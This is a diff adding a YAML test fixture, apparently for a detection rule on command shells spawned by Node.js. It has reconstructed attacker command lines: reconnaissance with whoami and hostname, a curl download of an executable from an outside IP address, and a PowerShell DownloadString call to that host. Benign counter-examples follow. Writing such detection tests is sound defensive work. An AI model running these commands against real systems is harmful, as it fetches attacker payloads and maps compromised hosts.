@@ -1,0 +1,54 @@
+evidence:
+  - 'the command runs as a child of the Node.js process'
+  - 'The first commands are whoami and hostname'
+  - 'the attacker runs "echo ALIVE" through the same flaw'
+positives:
+  - name: account check
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "whoami & hostname"'
+  - name: download
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "curl http://167.254.242.39/cellbudget.exe -o C:\app\cellbudget.exe"'
+  - name: hash check
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "certutil -hashfile C:\app\cellbudget.exe SHA256"'
+  - name: connection test
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "powershell -c (New-Object Net.WebClient).DownloadString(''http://167.254.242.39'')"'
+  - name: repeated check
+    origin: reconstructed
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "echo ALIVE"'
+negatives:
+  - name: a build script
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'C:\Windows\system32\cmd.exe /d /s /c "vite build"'
+  - name: an administrator types whoami
+    origin: synthetic
+    event:
+      Image: 'C:\Windows\System32\cmd.exe'
+      ParentImage: 'C:\Windows\explorer.exe'
+      CommandLine: 'cmd.exe /k whoami'
+  - name: Node.js starts another program
+    origin: synthetic
+    event:
+      Image: 'C:\Program Files\nodejs\node.exe'
+      ParentImage: 'C:\Program Files\nodejs\node.exe'
+      CommandLine: 'node.exe fetch.js --engine curl --url https://intranet.example.com'
